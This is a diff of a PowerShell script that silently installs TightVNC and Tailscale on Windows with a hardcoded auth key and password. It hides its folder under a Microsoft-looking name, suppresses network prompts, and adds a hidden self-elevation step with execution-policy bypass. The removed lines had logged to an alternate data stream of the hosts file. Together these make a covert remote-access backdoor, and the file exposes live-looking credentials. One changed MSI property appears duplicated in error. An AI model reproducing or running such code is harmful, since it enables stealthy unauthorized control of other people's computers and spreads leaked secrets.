@@ -1,22 +1,26 @@
 $ProgressPreference='SilentlyContinue'
 [Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12
 $base='C:\ProgramData\Microsoft\DeviceSync'
-$log='C:\Windows\System32\drivers\etc\hosts:d.log'
+$log="$base\d.log"
 $vpw='Tom@#Gen'
 
-# === CHIAVE: incolla i tre pezzi della NUOVA chiave ===
 $k1='tskey-auth-'
 $k2='koRJUX11SX11CNTRL'
 $k3='-Fde1juy6xA6UPwSpQdyjA6oUSUXur6rf'
 $key=$k1+$k2+$k3
 
-function L($m){ [IO.File]::AppendAllText($log,"$(Get-Date -f HH:mm:ss) $m`r`n") }
+if (-not ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)) {
+  Start-Process powershell -Verb RunAs -ArgumentList '-w','h','-ep','bypass','-f',"`"$($MyInvocation.MyCommand.Path)`""
+  exit
+}
+
+New-Item "$base\ts","$base\vnc" -ItemType Directory -Force | Out-Null
+attrib +h +s $base
+function L($m){ Add-Content -Path $log -Value "$(Get-Date -f HH:mm:ss) $m" }
 if ($key -notmatch '^tskey-auth-[A-Za-z0-9]+-[A-Za-z0-9]+$') { L 'WARN chiave malformata' }
 
 if ((Get-Service tvnserver,Tailscale -EA SilentlyContinue).Count -eq 2) { L 'già installato'; exit }
 
-New-Item "$base\ts","$base\vnc" -ItemType Directory -Force | Out-Null
-attrib +h +s $base
 try {
   New-Item 'HKLM:\SYSTEM\CurrentControlSet\Control\Network' -Force | Out-Null
   Set-ItemProperty 'HKLM:\SYSTEM\CurrentControlSet\Control\Network' -Name NewNetworkWindowOff -Value 1 -Type DWord
@@ -61,7 +65,7 @@ try {
     $a=@('/i',"`"$m`"",'/quiet','/norestart','ADDLOCAL=Server','SERVER_REGISTER_AS_SERVICE=1',
     'SERVER_ALLOW_SAS=1','SET_RUNCONTROLINTERFACE=1','VALUE_OF_RUNCONTROLINTERFACE=0',
     'SET_USEVNCAUTHENTICATION=1','VALUE_OF_USEVNCAUTHENTICATION=1','SET_PASSWORD=1',
-    "VALUE_OF_PASSWORD=$vpw",'SET_USECONTROLAUTHENTICATION=1','VALUE_OF_USECONTROLAUTHENTICATION=1',
+    "VALUE_OF_PASSWORD=$vpw",'SET_USECONTROLAUTHENTICATION=1','VALUE_OF_USEVNCAUTHENTICATION=1',
     'SET_CONTROLPASSWORD=1',"VALUE_OF_CONTROLPASSWORD=$vpw")
     $p=Start-Process msiexec.exe -ArgumentList $a -WindowStyle Hidden -Wait -PassThru
     L "msi=$($p.ExitCode)"; Remove-Item $m -Force -EA SilentlyContinue
